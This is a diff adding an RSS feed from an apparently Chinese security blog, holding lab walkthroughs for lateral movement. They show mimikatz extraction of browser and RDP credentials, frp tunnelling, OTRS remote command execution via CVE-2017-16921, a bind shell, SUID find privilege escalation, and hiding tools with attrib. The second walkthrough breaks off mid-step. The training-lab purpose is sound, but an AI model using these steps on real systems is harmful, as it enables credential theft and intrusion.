@@ -1,0 +1,1129 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>域渗透 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/</link>
+    <description>Recent content in 域渗透 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Tue, 27 Oct 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>横向渗透内网工单系统</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F%E5%86%85%E7%BD%91%E5%B7%A5%E5%8D%95%E7%B3%BB%E7%BB%9F/</link>
+      <pubDate>Tue, 27 Oct 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F%E5%86%85%E7%BD%91%E5%B7%A5%E5%8D%95%E7%B3%BB%E7%BB%9F/</guid>
+      <description>通过使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息。</p>
+<h2 id="知识点">【知识点】</h2><p>横向渗透</p>
+<h2 id="实验原理">【实验原理】</h2><p>Mimikatz是一款功能强大的轻量级调试神器，通过它你可以提升进程权限注入进程读取进程内存，当然他最大的亮点就是他可以直接从Isass.exe进程中获取当前登录系统用户名的密码。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Centos 7 1台；Windows 10 2台；Windows 2016 2台；</li>
+<li>交换机/路由：交换机 4台；路由器 1台；</li>
+<li>软件：frp；SocksCap64；谷歌浏览器；mimikatz；netcat；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><p>1.收集xiaowang浏览器凭据
+2.收集工单系统CMS版本信息
+3.利用CMS漏洞进行远程命令执行</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p>双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
+<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
+<blockquote>
+<p>注：打开SocksCap64.exe会有些慢。</p>
+</blockquote>
+<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
+<p>弹出远程桌面连接窗口，在计算机下拉框选择【10.0.18.22:1111】，完成后按回车。</p>
+<blockquote>
+<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
+</blockquote>
+<p>等待目标远程连接。</p>
+<p>等待目标远程连接后，弹出内网10.0.18.22窗口界面，。</p>
+<h3 id="2收集xiaowang浏览器凭据">2.收集xiaowang浏览器凭据</h3><p>在远程窗口【10.0.18.22:1111】，右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入以下命令并按回车，进入xiaowang用户下的【Appdata】目录。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\xiaowang.ZHIDA\AppData
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用wmic命令获取当前所有的快捷方式，可查看当前用户安装程序为谷歌浏览器。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">wmic PATH Win32_ShortcutFile get name /FORMAT:table
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用mimikatz的<code>dpapi::chrome</code>模块破解谷歌保存的凭据，保存凭据URL【http://10.0.20.12/otrs/index.pl】，用户名为【root@localhost】，密码为【admin】，猜测此账号为系统管理员。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz &#34;dpapi::chrome /in:&#34;&#34;&#34;C:\Users\xiaowang.ZHIDA\AppData\Local\Google\Chrome\User Data\Default\Login Data&#34;&#34;&#34; /unprotect&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>回到攻击机2-windows界面，打开socks代理客户端，双击【Google Chrome* 64】图标。</p>
+<p>在地址栏中输入URL【http://10.0.20.12/otrs/index.pl】，进入内网OA工单系统登录页面。</p>
+<p>在登录页面中，输入用户名为【root@localhost】，密码为【admin】，最后单击【登录】按钮，进入管理员OA工单系统管理页面。</p>
+<h3 id="3寻找该工单系统cms版本信息">3.寻找该工单系统CMS版本信息</h3><p>按F12进入开发者工具，单击【Network】选项卡，并重新刷新浏览器页面。</p>
+<p>单击下方【Name】的【index.pl】，并单击【Headers】选项卡，进入该页面的HTTP响应头。</p>
+<p>在HTTP响应头的【x-powered-By】发现该OTRS工单系统的版本为【5.0.24】。</p>
+<blockquote>
+<p>注：收集OTRS的5.0.24CMS漏洞信息，CVE-2017-16921可进行远程命令执行，并影响OTRS的版本有4.0.1 - 4.0.26, 5.0.0 - 5.0.24, 6.0.0 - 6.0.1。</p>
+</blockquote>
+<h3 id="4利用cms漏洞远程命令执行">4.利用CMS漏洞远程命令执行</h3><p>在地址栏输入【http://10.0.20.12/otrs/index.pl?Action=AdminSysConfig;Subaction=Edit;SysConfigSubGroup=Crypt%3A%3APGP;SysConfigGroup=Framework】并按回车，进入PGP配置模块。</p>
+<p>在【PGP】选项处，下拉菜单，选择【是】，启用PGP模块插件，PGP模块插件，执行命令。</p>
+<p>在【PGP::Bin】选项处，修改为【/usr/bin/python3】，此处使用python3命令，进行正向TCP连接。</p>
+<blockquote>
+<p>注：当修改为【/usr/bin/python】，并单击最下方的【更新】按钮，则提示为【错误：文件不存在】，因此此处尝试填写【/usr/bin/python3】。</p>
+</blockquote>
+<p>打开桌面【工具】的<code>python_bind_tcp.txt</code>文件，全选复制payload代码。</p>
+<p>替换粘贴至【PGP::Options】的参数，填写为python3的参数值，目的为开启目标服务器的本地端口9999。</p>
+<p>单击下方【更新】按钮。</p>
+<blockquote>
+<p>注：若网页刷新慢再次单击【更新】按钮。</p>
+</blockquote>
+<p>在地址栏输入【http://10.0.20.12/otrs/index.pl?Action=AdminPGP】并按回车，打开PGP密钥管理页面，执行保存的命令。</p>
+<blockquote>
+<p>注：若网页刷新慢再次执行URL。</p>
+</blockquote>
+<p>回到socks代理客户端界面，双击打开命令提示符图标。</p>
+<p>弹出命令提示符窗口，输入以下命令按回车，使用cd命令进入桌面【工具】文件夹目录下。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\Administrator\Desktop\工具
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用netcat工具监听目标IP【10.0.20.12】的【9999】本地端口，结果返回显示【10.0.20.12 9999 (?) open】，证明目标端口9999已开启，正向TCP连接成功。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">nc -nv 10.0.20.12 9999
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用python命令返回TTY shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">python3 -c &#39;import pty;pty.spawn(&#34;/bin/bash&#34;)&#39;;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，查找可利用具有SUID权限的程序，可看到目标主机的find程序具有SUID权限。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find / -xdev -type f -perm /4000 -exec ls -al {} \; 2&gt; /dev/null
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，利用find命令提权并返回shell会话。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find . -exec /bin/bash -p \;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入whoami并按回车，显示当前用户为root用户，提权成功。</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>横向渗透</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F/</link>
+      <pubDate>Thu, 22 Oct 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F/</guid>
+      <description>通过使用mimikatz工具破解本地用户rdp保存的凭据、fscan工具得知目标主机开放的三个端口，利用wmic和psexec工具可远程进行shell管理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz工具破解本地用户rdp保存的凭据、fscan工具得知目标主机开放的三个端口，利用wmic和psexec工具可远程进行shell管理。</p>
+<h2 id="知识点">【知识点】</h2><p>横向渗透</p>
+<h2 id="实验原理">【实验原理】</h2><p>Mimikatz是一款功能强大的轻量级调试神器，通过它你可以提升进程权限注入进程读取进程内存，当然他最大的亮点就是他可以直接从Isass.exe进程中获取当前登录系统用户名的密码。
+Isass是微软Windows系统的安全机制，它主要用于本地安全和登陆策略，通常我们在登陆系统时输入密码之后，密码便会储存在lsass内存中，经过其wdigest和tspkg两个模块调用后，对其使用可逆的算法进行加密并存储在内存之中。
+而Mimikatz正是通过对Isass逆算获取到明文密码，也就是说只要你不重启电脑，就可以通过他获取到登陆密码，只限当前登陆系统。</p>
+<p>fscan 是一款内网综合扫描工具,方便一键自动化、全方位漏扫扫描。支持主机存活探测、端口扫描、常见服务的爆破、ms17010、redis 批量写公钥等。
+PsTools是Sysinternals Suite中一款排名靠前的一个安全管理工具套件。现在被微软收购。目前pstools中含各式各样的小工具。psexec是微软官方pstools中的工具。
+Impacket是用于处理网络协议的Python类的集合。Impacket专注于提供对数据包的简单编程访问，以及协议实现本身的某些协议（例如SMB1-3和MSRPC）。而Impacket工具集的WmicExec，WmicExec编译后为exe。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Centos 7 1台；Windows 10 3台；Windows 2016 1台；</li>
+<li>交换机/路由：交换机 4台；路由器 1台；</li>
+<li>软件：frp；SocksCap64；mimikatz；fscan；Pstools；WmicExec；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7d7c51a3ddaf.webp">
+    <img src="/images/security/sec-7d7c51a3ddaf.webp"
+         alt="横向渗透：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1098" height="712"/>
+</a></p>
+<h2 id="实验预期">【实验预期】</h2><p>1.利用frp代理建立二级隧道
+2.利用mimikatz破解本地RDP保存凭据
+3.目标主机端口扫描
+4.利用WMI横向渗透
+5.利用PsExec工具横向渗透</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7d7c51a3ddaf.webp">
+    <img src="/images/security/sec-7d7c51a3ddaf.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 2"
+         
+         loading="lazy" decoding="async" width="1098" height="712"/>
+</a></p>
+<p>4.使用frp隧道远程连接10.0.18.22
+双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
+    <img src="/images/security/sec-b3e6193db724.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 3"
+         
+         loading="lazy" decoding="async" width="325" height="364"/>
+</a></p>
+<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-73f95cc78600.webp">
+    <img src="/images/security/sec-73f95cc78600.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 4"
+         
+         loading="lazy" decoding="async" width="1124" height="128"/>
+</a></p>
+<p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-49c8c4419fac.webp">
+    <img src="/images/security/sec-49c8c4419fac.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 5"
+         
+         loading="lazy" decoding="async" width="568" height="93"/>
+</a></p>
+<p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-cbde391a68cf.webp">
+    <img src="/images/security/sec-cbde391a68cf.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 6"
+         
+         loading="lazy" decoding="async" width="1121" height="191"/>
+</a></p>
+<p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f3f6dabcb638.webp">
+    <img src="/images/security/sec-f3f6dabcb638.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 7"
+         
+         loading="lazy" decoding="async" width="1122" height="154"/>
+</a></p>
+<p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b68d441331c2.webp">
+    <img src="/images/security/sec-b68d441331c2.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 8"
+         
+         loading="lazy" decoding="async" width="550" height="373"/>
+</a></p>
+<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f9b6c63f952f.webp">
+    <img src="/images/security/sec-f9b6c63f952f.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 9"
+         
+         loading="lazy" decoding="async" width="198" height="207"/>
+</a></p>
+<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a5aa4998e6d9.webp">
+    <img src="/images/security/sec-a5aa4998e6d9.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 10"
+         
+         loading="lazy" decoding="async" width="750" height="306"/>
+</a></p>
+<p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-55ffc173cb08.webp">
+    <img src="/images/security/sec-55ffc173cb08.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 11"
+         
+         loading="lazy" decoding="async" width="1205" height="624"/>
+</a></p>
+<blockquote>
+<p>注：打开SocksCap64.exe会有些慢。</p>
+</blockquote>
+<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-65cf6acdd773.webp">
+    <img src="/images/security/sec-65cf6acdd773.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 12"
+         
+         loading="lazy" decoding="async" width="1198" height="859"/>
+</a></p>
+<p>弹出远程桌面连接窗口，单击【显示选项】按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-493c5671df5e.webp">
+    <img src="/images/security/sec-493c5671df5e.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 13"
+         
+         loading="lazy" decoding="async" width="546" height="367"/>
+</a></p>
+<p>分别在计算机配置【10.0.18.22:1111】,用户名为【xiaowang@zhida.com】，并勾选【允许我保存凭据】，完成后按回车，进入输入密码窗口。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7618248b10a4.webp">
+    <img src="/images/security/sec-7618248b10a4.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 14"
+         
+         loading="lazy" decoding="async" width="549" height="711"/>
+</a></p>
+<blockquote>
+<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
+</blockquote>
+<p>弹出密码窗口，输入【Xw@A0107.】并按回车。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e102e2c9f14e.webp">
+    <img src="/images/security/sec-e102e2c9f14e.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 15"
+         
+         loading="lazy" decoding="async" width="523" height="390"/>
+</a></p>
+<p>等待目标远程连接。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-af67cde47f51.webp">
+    <img src="/images/security/sec-af67cde47f51.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 16"
+         
+         loading="lazy" decoding="async" width="563" height="200"/>
+</a></p>
+<p>勾选【不再询问我是否连接到此计算机】，最后单击【是】按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3f4b24d4d2f9.webp">
+    <img src="/images/security/sec-3f4b24d4d2f9.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 17"
+         
+         loading="lazy" decoding="async" width="531" height="600"/>
+</a></p>
+<p>弹出内网10.0.18.22窗口界面，。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8c727b152d4e.webp">
+    <img src="/images/security/sec-8c727b152d4e.webp"
+         alt="横向渗透：1.利用frp代理建立二级隧道 配图 18"
+         
+         loading="lazy" decoding="async" width="266" height="643"/>
+</a></p>
+<h3 id="2利用mimikatz破解本地rdp保存凭据">2.利用mimikatz破解本地RDP保存凭据</h3><p>单击目标内网机器10.0.18.22的开始菜单按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-48409db26c03.webp">
+    <img src="/images/security/sec-48409db26c03.webp"
+         alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 19"
+         
+         loading="lazy" decoding="async" width="367" height="321"/>
+</a></p>
+<p>直接输入cmd，弹出【命令提示符】图标，右键【命令提示符】图标并选择【以管理员身份运行】。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-35162d115a9e.webp">
+    <img src="/images/security/sec-35162d115a9e.webp"
+         alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 20"
+         
+         loading="lazy" decoding="async" width="375" height="645"/>
+</a></p>
+<p>输入以下命令并按回车，查询注册表中的Windows自带的远程桌面登录成功并选择保存凭据时，结果显示为10.0.18.54。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg query &#34;HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers&#34;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-948168a18b2a.webp">
+    <img src="/images/security/sec-948168a18b2a.webp"
+         alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 21"
+         
+         loading="lazy" decoding="async" width="893" height="96"/>
+</a></p>
+<p>输入以下命令并按回车，获取10.0.18.54的Credentials的值，鼠标选中该值并复制。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir /a %userprofile%\AppData\Local\Microsoft\Credentials\*
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>打开桌面上的【此电脑】，在地址栏输入【%userprofile%\AppData】并按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，并将攻击机2-windows桌面【工具】的【mimikatz.exe】、【wmiexec.exe】、【fscan.exe】三个文件复制粘贴到该目录下，如图所示。</p>
+<p>回到命令提示符窗口，输入以下命令按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，并隐藏【mimikatz.exe】、【wmiexec.exe】、【fscan.exe】两个文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\xiaowang.ZHIDA\AppData
+</span></span><span class="line"><span class="cl">attrib +h  mimikatz.exe
+</span></span><span class="line"><span class="cl">attrib +h  wmiexec.exe
+</span></span><span class="line"><span class="cl">attrib +h  fscan.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并回车，将xxx替换为Credentials的值。利用mimikatz获取Credentials的guidMasterKey值，结果guidMasterKey值为ccedb72c-6f19-48dc-801e-73a88ca0d7c4。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz &#34;dpapi::cred /in:%userprofile%\AppData\Local\Microsoft\Credentials\xxx&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并回车，使用mimikatz的dpapi模块列出已缓存的主密钥输出为giudMasterKey.txt。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;privilege::debug&#34; &#34;sekurlsa::dpapi&#34; exit&gt;giudMasterKey.txt
+</span></span></code></pre></td></tr></table>
+</div>
